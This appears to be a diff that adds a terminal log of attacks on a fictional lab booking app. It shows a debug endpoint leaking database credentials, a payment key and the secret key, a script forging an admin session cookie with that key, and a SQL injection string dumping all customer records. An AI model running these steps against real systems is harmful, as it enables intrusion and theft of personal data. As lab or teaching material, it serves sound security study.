@@ -1,0 +1,17 @@
+$ curl /debug/config
+{"DATABASE_URL":"postgresql://booking:VetLab-Pg-2026x@db.examplevet.example:5432/booking","DEBUG_ENDPOINTS":"True","PAYMENT_API_KEY":"pay_lab_7Hq2Kx9Lm4Pz8Rt1Vw6Yb3Nc5Df0Gj2","SECRET_KEY":"c2f8d3a91b7e4f60a5d2e8b47c1f9a03"}
+  [HTTP 200]
+
+$ curl /admin/reports            # no session
+HTTP 403
+$ python3 forge_session.py <key>
+eyJ1c2VyIjoibWFsbG9yeSIsInJvbGUiOiJhZG1pbiJ9…
+$ curl -b session=<forged> /admin/reports
+{"report":"monthly revenue (fictional)","viewer":"mallory"}
+  [HTTP 200]
+$ curl -b <alice> "/search?name=Sam Rivera"
+[["Sam Rivera","555-0101"]]
+
+$ curl -b <alice> "/search?name=x' OR '1'='1"
+[["Sam Rivera","555-0101"],["Alex Chen","555-0102"],["Jo Patel","555-0103"]]
+
